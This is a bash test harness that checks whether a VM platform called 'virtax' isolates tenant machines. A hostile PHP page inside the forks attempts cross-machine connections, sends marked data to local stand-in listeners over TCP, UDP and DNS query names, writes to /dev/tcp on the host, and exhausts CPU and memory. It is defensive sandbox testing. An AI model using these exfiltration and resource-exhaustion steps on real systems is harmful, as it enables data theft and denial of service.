@@ -1,0 +1,323 @@
+#!/usr/bin/env bash
+# The attacks that say something only on virtax: X5, X6, X7a, X7b and X11b, each with its defence and
+# without it. The machines are forks of the real class app with the hostile page, made as our adapter makes
+# them: 1 processor, 512 MiB, a network each, no way out.
+#
+#     live.sh             on virtax, in the VM of infra/. Nobody else may be using the VM
+#     live.sh rehearse    the same scenes with containers. It shows that the script works, and nothing
+#                         about virtax. X6b and X7b have no rehearsal: containers have nothing like it
+#
+# Nothing goes to a computer that isn't ours. "The outside" is a listener on this computer, on 127.0.0.1.
+# For X6b, a rule in the VM sends the questions of virtax's name server to a name server of ours there.
+# What an attacker says about itself decides nothing: the other machine, the listener or the server does.
+# However it ends, it removes its machines, the rule and the listeners.
+set -euo pipefail
+
+HERE=$(cd "$(dirname "$0")" && pwd)
+ROOT=$(cd "$HERE/../.." && pwd)
+. "$ROOT/infra/lib.sh"
+case "${1:-}" in
+'') live=yes ;;
+rehearse) live= ;;
+*) die "usage: $0 [rehearse]" ;;
+esac
+
+RUN=attacks-$(random)
+LABEL=attacks=$RUN
+PORT=18119 # the listener, on this computer and in the VM
+NAMES=5355 # our name server in the VM
+PAGE=/var/www/html/pages/hostile.php
+TOO_MUCH=1024 # MiB that the attacker wants, more than a fork has
+in_vm() { "$INFRA/vm.sh" ssh "$@"; }
+
+work=$(mktemp -d)
+listener=''
+clean() {
+    local code=$?
+    trap - EXIT
+    if [ -n "$live" ]; then
+        [ -z "$listener" ] || kill "$listener" 2>/dev/null || true
+        remove_labelled "$LABEL" || remove_labelled "$LABEL" || code=1
+        [ "$(in_vm bash -s <<'REMOTE'
+sudo nft delete table ip attacks 2>/dev/null
+sudo systemctl stop attacks-names attacks-server 2>/dev/null
+rm -f ~/attacks-live/{outside.py,names,server}
+[ ! -d ~/attacks-live ] || rmdir ~/attacks-live
+if sudo nft list table ip attacks >/dev/null 2>&1; then echo "the rule is still there"; else echo removed; fi
+REMOTE
+        )" = removed ] || { say "still in the VM: a part of the listeners or the rule"; code=1; }
+    else
+        local id
+        for id in $(docker ps -aq --filter "label=$LABEL"); do docker rm -fv "$id" >/dev/null || code=1; done
+        for id in $(docker network ls -q --filter "label=$LABEL"); do docker network rm "$id" >/dev/null || code=1; done
+    fi
+    docker image rm "$RUN-app" "$RUN-hostile" >/dev/null 2>&1 || true
+    rm -f "${work:?}"/{outside,rows,Dockerfile,hostile.php}
+    rmdir "${work:?}" || code=1
+    [ "$code" = 0 ] && say "all as expected, everything removed" || say "FAILED, see above"
+    exit "$code"
+}
+
+if [ -n "$live" ]; then
+    use_our_vm
+    machines=$(ids machine)
+    [ -z "$machines" ] || die "somebody uses the VM: there are machines"
+    in_vm '[ ! -e ~/attacks-live ] && ! sudo nft list table ip attacks >/dev/null 2>&1' ||
+        die "there is a rest of an earlier run in the VM"
+fi
+trap clean EXIT
+
+# What differs between virtax and containers. An id is a machine or a container.
+if [ -n "$live" ]; then
+    network() { vx network create --name "$RUN-$1" --label "$LABEL" --json | made; }
+    fork() { # NAME NETWORK none|all
+        local copy
+        copy=$(vx disk copy "$frozen" --name "$1" --label "$LABEL" --json | made)
+        vx disk wait "$copy" >/dev/null
+        vx machine create "$copy" --point "$point" --name "$1" --label "$LABEL" \
+            --net "eth0=$2" --egress "eth0=$3" --wait --json | made
+    }
+    whole() { # NAME NETWORK MEMORY: not a fork, because a fork has the size of its point
+        local boot
+        boot=$(vx disk from-image "$VIRTAX_REGISTRY/attacks:live" --name "$1" --label "$LABEL" --json | made)
+        vx disk wait "$boot" >/dev/null
+        vx machine create "$boot" --name "$1" --label "$LABEL" --cpus 1 --memory "$3" \
+            --net "eth0=$2" --egress eth0=none --wait --json | made
+    }
+    inside() { local id=$1; shift; vx machine exec "$id" --no-terminal --timeout 40s -- "$@"; }
+    hostile() { local id=$1; shift; vx machine exec "$id" --no-terminal --timeout 40s --user www-data -- php "$PAGE" "$@"; }
+    address() { vx machine get "$1" --json | jq -er '[.shape.devices[] | select(.kind == "net") | .address][0] // error("no address")'; }
+    log_of() { vx machine logs "$1"; }
+    on_server() { in_vm bash -s -- "$@"; }
+    # The most that the server lost in 8 seconds, in MiB.
+    free_now() { in_vm "awk '/^MemAvailable:/ {print int(\$2 / 1024)}' /proc/meminfo"; }
+    taken() { # ID FREE-BEFORE
+        local least
+        least=$(in_vm 'for _ in $(seq 16); do awk "/^MemAvailable:/ {print int(\$2 / 1024)}" /proc/meminfo; sleep 0.5; done' | sort -n | head -1)
+        echo $(($2 - least))
+    }
+else
+    network() { docker network create --internal --label "$LABEL" "$RUN-$1" >/dev/null && echo "$RUN-$1"; }
+    container() { # NAME NETWORK MEMORY
+        docker run -d --name "$RUN-$1" --label "$LABEL" --network "$2" --cpus 1 --memory "$3" --memory-swap "$3" "$RUN-hostile"
+    }
+    fork() {
+        local id
+        id=$(container "$1" "$2" 512m)
+        [ "$3" = none ] || docker network connect "$RUN-out" "$id"
+        echo "$id"
+    }
+    whole() { container "$1" "$2" "${3,,}"; }
+    inside() { local id=$1; shift; docker exec "$id" "$@"; }
+    hostile() { local id=$1; shift; docker exec -u www-data "$id" php "$PAGE" "$@"; }
+    address() { docker inspect "$1" --format '{{range .NetworkSettings.Networks}}{{.IPAddress}} {{end}}' | cut -d ' ' -f 1; }
+    log_of() { docker logs "$1" 2>&1; }
+    on_server() { bash -s -- "$@"; }
+    free_now() { echo 0; }
+    taken() {
+        for _ in $(seq 16); do inside "$1" cat /sys/fs/cgroup/memory.current; sleep 0.5; done |
+            sort -n | tail -1 | awk '{print int($1 / 1048576)}'
+    }
+fi
+
+failed=0
+row() { # ATTACK WHAT WITHOUT EXPECTED SEEN [NOTE]
+    jq -nc --arg attack "$1" --arg what "$2" --arg without "$3" --arg expected "$4" --arg seen "$5" --arg note "${6:-}" \
+        '{attack: $attack, what: $what, without: [$without | select(. != "")], expected: $expected, seen: $seen}
+        + if $note == "" then {} else {note: $note} end' | tee -a "$work/rows" >&2
+    [ "$4" = "$5" ] || { say "FAILED  $1: wanted $4, saw $5"; failed=1; }
+}
+soon() { for _ in $(seq 50); do if "$@"; then return; fi; sleep 0.2; done; return 1; }
+quietly() { "$@" >/dev/null 2>&1; }
+mark() { MARK=$(random); }
+
+# The attacker tries until the mark arrives, five times at most: a new fork's network needs a moment.
+# `heard` says whether it did, where nobody hostile can change the answer.
+tries() { # HEARD... -- ATTACK...
+    local heard=()
+    while [ "$1" != -- ]; do heard+=("$1"); shift; done
+    shift
+    for _ in 1 2 3 4 5; do
+        "$@" >/dev/null 2>&1 || true
+        sleep 0.3
+        if "${heard[@]}"; then echo works; return; fi
+    done
+    echo stopped
+}
+in_web_log() { local log; log=$(log_of "$1") || die "no log of $1"; grep -q "$MARK" <<<"$log"; }
+at_port() { inside "$1" sh -c "grep -q $MARK /var/tmp/heard-$2 2>/dev/null"; }
+outside_heard() { # tcp|udp
+    if [ -n "$live" ]; then grep -q "^$1 .*$MARK" "$work/outside"
+    else docker exec "$RUN-outside" grep -q "^$1 .*$MARK" /tmp/heard; fi
+}
+server_heard() { in_vm grep -q "$MARK" "attacks-live/$1"; }
+
+say "== the image: the class app with the hostile page"
+docker build -q -t "$RUN-app" "$ROOT/guests/class-app" >/dev/null
+cp "$ROOT/guests/hostile/full/pages/hostile.php" "${work:?}/"
+printf 'FROM %s\nCOPY --chmod=644 hostile.php %s\n' "$RUN-app" "$PAGE" >"${work:?}/Dockerfile"
+docker build -q -t "$RUN-hostile" "${work:?}" >/dev/null
+
+say "== the listeners"
+if [ -n "$live" ]; then
+    docker tag "$RUN-hostile" "$VIRTAX_REGISTRY_PUSH/attacks:live"
+    docker push -q "$VIRTAX_REGISTRY_PUSH/attacks:live" >/dev/null
+    docker image rm "$VIRTAX_REGISTRY_PUSH/attacks:live" >/dev/null
+    python3 -I "$HERE/outside.py" serve 127.0.0.1 "$PORT" "$work/outside" &
+    listener=$!
+    soon grep -qs ready "$work/outside" || die "no listener on this computer"
+    OUT=10.0.2.2 # QEMU's name for this computer's 127.0.0.1
+    in_vm 'mkdir ~/attacks-live && cat >~/attacks-live/outside.py' <"$HERE/outside.py"
+    [ "$(in_vm bash -s -- "$PORT" "$NAMES" <<'REMOTE'
+set -euo pipefail
+cd ~/attacks-live
+start() { sudo systemd-run -q --collect --unit="$1" -p User=ubuntu python3 -I "$PWD/outside.py" "${@:2}"; }
+start attacks-server serve 0.0.0.0 "$1" "$PWD/server"
+start attacks-names names 127.0.0.1 "$2" "$PWD/names"
+for _ in $(seq 50); do if grep -qs ready server && grep -qs ready names; then break; fi; sleep 0.1; done
+grep -q ready server && grep -q ready names
+# The second chain makes sure that nothing leaves if the first one misses something.
+sudo nft -f - <<NFT
+table ip attacks {
+    chain names {
+        type nat hook output priority -100; policy accept;
+        ip daddr { 1.1.1.1, 8.8.8.8 } udp dport 53 redirect to :$2
+    }
+    chain stay {
+        type filter hook postrouting priority 0; policy accept;
+        ip daddr { 1.1.1.1, 8.8.8.8 } meta l4proto { tcp, udp } th dport 53 drop
+    }
+}
+NFT
+echo ready
+REMOTE
+    )" = ready ] || die "no listeners in the VM"
+else
+    docker network create --label "$LABEL" "$RUN-out" >/dev/null
+    docker run -d --name "$RUN-outside" --label "$LABEL" --network "$RUN-out" -v "$HERE/outside.py:/outside.py:ro" \
+        python:3.13-alpine@sha256:2dafa4c95926379dcc636436837cce19e084c7c42cf65f141e011529febca06e \
+        python -I /outside.py serve 0.0.0.0 "$PORT" /tmp/heard >/dev/null
+    soon quietly docker exec "$RUN-outside" grep -q ready /tmp/heard || die "no listener"
+    OUT=$(address "$RUN-outside")
+fi
+
+say "== the machines"
+of_ana=$(network ana) of_ben=$(network ben) of_data=$(network data) of_open=$(network open)
+if [ -n "$live" ]; then
+    source=$(whole source "$of_open" 512M)
+    soon quietly inside "$source" curl -sf http://127.0.0.1/health || die "the app does not start"
+    point=$(vx machine capture "$source" --name "$RUN" --label "$LABEL" --json | made)
+    vx point wait "$point" >/dev/null
+    frozen=$(vx point get "$point" --json | jq -er '.disks[] | select(.name == "boot") | .disk')
+    remove_machine "$source"
+fi
+ana=$(fork ana "$of_ana" none)
+ben=$(fork ben "$of_ben" none)
+near_ben=$(fork near-ben "$of_ben" none) # without the defence of X5
+data=$(fork data "$of_data" none)        # a listener on 5432 in place of Postgres
+near_data=$(fork near-data "$of_data" none)
+open=$(fork open "$of_open" all)
+ben_at=$(address "$ben") data_at=$(address "$data")
+# From the server. So a machine that reaches nothing below does have a network.
+answers() { on_server "http://$(address "$1")/health" <<<'curl -sf -m 5 -o /dev/null "$1"'; }
+for id in "$ana" "$ben" "$near_ben" "$data" "$near_data" "$open"; do
+    soon quietly answers "$id" || die "a machine does not answer the server"
+done
+for id in "$ben" "$data"; do
+    inside "$id" sh -c "php $PAGE listen 5432 >/dev/null 2>&1 &"
+    soon quietly inside "$id" php "$PAGE" reach tcp 127.0.0.1 5432 ready || die "no listener on 5432"
+done
+
+say "== X5: another fork"
+what='the web server of another fork'
+get() { hostile "$1" reach tcp "$ben_at" 80 "GET /$MARK HTTP/1.0"$'\r\n\r\n'; }
+mark; row X5 "$what" '' stopped "$(tries in_web_log "$ben" -- get "$ana")"
+mark; row X5 "$what" 'one network for each fork' works "$(tries in_web_log "$ben" -- get "$near_ben")"
+what='another port of another fork'
+mark; row X5 "$what" '' stopped "$(tries at_port "$ben" 5432 -- hostile "$ana" reach tcp "$ben_at" 5432 "$MARK"$'\n')"
+mark; row X5 "$what" 'one network for each fork' works "$(tries at_port "$ben" 5432 -- hostile "$near_ben" reach tcp "$ben_at" 5432 "$MARK"$'\n')"
+
+say "== X6a: the outside"
+for kind in tcp udp; do
+    what="a listener outside, over $kind"
+    mark; row X6a "$what" '' stopped "$(tries outside_heard "$kind" -- hostile "$ana" reach "$kind" "$OUT" "$PORT" "$MARK"$'\n')"
+    mark; row X6a "$what" 'egress none' works "$(tries outside_heard "$kind" -- hostile "$open" reach "$kind" "$OUT" "$PORT" "$MARK"$'\n')"
+done
+
+if [ -n "$live" ]; then
+    say "== X6b: data in the name of a question"
+    what='data in the name of a DNS question'
+    mark; row X6b "$what" '' stopped "$(tries server_heard names -- hostile "$ana" name "$MARK.leak.example")"
+    mark; row X6b "$what" 'egress none' works "$(tries server_heard names -- hostile "$open" name "$MARK.leak.example")"
+fi
+
+say "== X7a: the database"
+what='the port of the database'
+mark; row X7a "$what" '' stopped "$(tries at_port "$data" 5432 -- hostile "$ana" reach tcp "$data_at" 5432 "$MARK"$'\n')"
+mark; row X7a "$what" 'a network for the database alone' works "$(tries at_port "$data" 5432 -- hostile "$near_data" reach tcp "$data_at" 5432 "$MARK"$'\n')"
+
+if [ -n "$live" ]; then
+    say "== X7b: a program on the server"
+    for at in 10.0.2.15 10.64.0.1; do
+        what="a program on the server, at $at"
+        mark; row X7b "$what" '' stopped "$(tries server_heard server -- hostile "$ana" reach tcp "$at" "$PORT" "$MARK"$'\n')"
+        mark; row X7b "$what, with egress to everything" '' stopped "$(tries server_heard server -- hostile "$open" reach tcp "$at" "$PORT" "$MARK"$'\n')"
+    done
+    from_server() { in_vm "echo $MARK | timeout 3 bash -c 'cat >/dev/tcp/10.0.2.15/$PORT'"; }
+    mark; row X7b 'the same call from the server itself' 'being a machine (no switch, see README.md)' works "$(tries server_heard server -- from_server)"
+fi
+
+say "== X11b: the processor"
+# The middle of 15 page times as the server sees them, in microseconds.
+page_time() {
+    local times
+    times=$(on_server "http://$(address "$1")/health" <<<'for _ in $(seq 15); do curl -sf -m 10 -o /dev/null -w "%{time_total}\n" "$1" || echo 10; done')
+    sort -n <<<"$times" | sed -n 8p | awk '{print int($1 * 1000000)}'
+}
+quiet=$(page_time "$ben")
+while_burning() { # MACHINE: what Ben sees meanwhile. "Works" is ten times as long as before.
+    hostile "$1" burn 32 12 >/dev/null 2>&1 &
+    local burning=$! now
+    sleep 1.5
+    now=$(page_time "$ben")
+    wait "$burning" || true
+    if [ "$now" -ge $((quiet * 10)) ]; then seen=works; else seen=stopped; fi
+    note="Ben's page: $quiet us before, $now us during"
+}
+what="all of the processor, so that the other person's page is ten times slower"
+while_burning "$ana"; row X11b "$what" '' stopped "$seen" "$note"
+while_burning "$ben"; row X11b "$what" 'a machine for each person' works "$seen" "$note"
+
+say "== X11b: the memory"
+large=$(whole large "$of_open" 1536M)
+soon quietly answers "$large" || die "the large machine does not answer"
+sleep 2 # until it has taken what it needs for itself
+while_filling() { # MACHINE: what the server loses. "Works" is most of what the attacker wanted.
+    local free got filling
+    free=$(free_now)
+    hostile "$1" fill "$TOO_MUCH" 8 12 >/dev/null 2>&1 &
+    filling=$!
+    got=$(taken "$1" "$free")
+    if quietly answers "$ben"; then note="Ben's page answers"; else note="Ben's page DOES NOT answer"; fi
+    wait "$filling" || true
+    if [ "$got" -ge $((TOO_MUCH * 85 / 100)) ]; then seen=works; else seen=stopped; fi
+    [ "$got" -ge 200 ] || die "it took only $got MiB, so the attack itself does not work"
+    note="it took $got MiB of the server, and wanted $TOO_MUCH. $note"
+}
+what="$TOO_MUCH MiB of the server's memory"
+while_filling "$ana"; row X11b "$what" '' stopped "$seen" "$note"
+[[ $note = *"page answers" ]] || failed=1
+while_filling "$large"; row X11b "$what" 'the size of a fork (512 MiB)' works "$seen" "$note"
+
+if [ -n "$live" ]; then
+    mkdir -p "$HERE/results"
+    result=$HERE/results/live-$(date -u +%F).json
+    changed=$(git -C "$ROOT" status --porcelain -- evidence/attacks/live.sh evidence/attacks/outside.py guests | head -1)
+    jq -n --arg date "$(date -u +%FT%TZ)" --arg commit "$(git -C "$ROOT" rev-parse HEAD)${changed:+ with changes that are not committed}" \
+        --arg virtax "$(vx version)" --arg kernel "$(in_vm uname -r)" --argjson failed "$failed" --slurpfile rows "$work/rows" \
+        '{command: "evidence/attacks/live.sh", date: $date, commit: $commit, passed: ($failed == 0),
+          versions: {virtax: $virtax, kernel: $kernel},
+          computer: "one server in a VM on a busy desktop: the times are not for publishing", rows: $rows}' >"$result"
+    say "${result#"$ROOT"/}"
+fi
+[ "$failed" = 0 ]
